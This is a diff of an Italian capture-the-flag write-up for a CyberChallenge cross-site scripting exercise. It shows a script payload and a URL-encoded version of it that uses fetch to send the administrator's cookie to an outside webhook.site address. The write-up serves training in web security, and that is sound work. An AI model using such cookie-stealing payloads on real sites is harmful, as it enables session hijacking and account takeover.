@@ -1,6 +1,6 @@
 # Cross-Site Scripting
 
-# XSS1
+## XSS1
 
 Ottenere il cookie dell'amministratore dal sito http://xss1.challs.cyberchallenge.it/. In JavaScript si può accedere al cookie con ```document.cookie```, in seguito si può inviare a sé stessi utilizzando un pingback all'indirizzo di https://webhook.site/. 
 
@@ -14,7 +14,7 @@ Per accedere al cookie corrente si usa ```document.cookie```, utilizzando il par
 ```html
 <script>fetch("https://webhook.site/<your-webhook>");</script>
 ```
-Tuttavia questo viene inviato dal proprio browser, bisogna farlo inviare dal server. Per effettuare questo, si prende l'URL risultante, e si passa come parametro di ```url```, in questo modo è il server, che contiene la flag, a mandare la richiesta:
+Tuttavia questo viene inviato dal proprio browser, e senza aver effettuato un login è vuoto, bisogna farlo inviare dal server. Per effettuare questo, si prende l'URL risultante, e si passa come parametro di ```url```, in questo modo è il server, che contiene la flag, a mandare la richiesta:
 ```
 http://xss1.challs.cyberchallenge.it/?html=%3Cscript%3Efetch%28%22https%3A%2F%2Fwebhook.site%2F%3Cyour-webhook%3E%22%29%3B%3C%2Fscript%3E
 ```
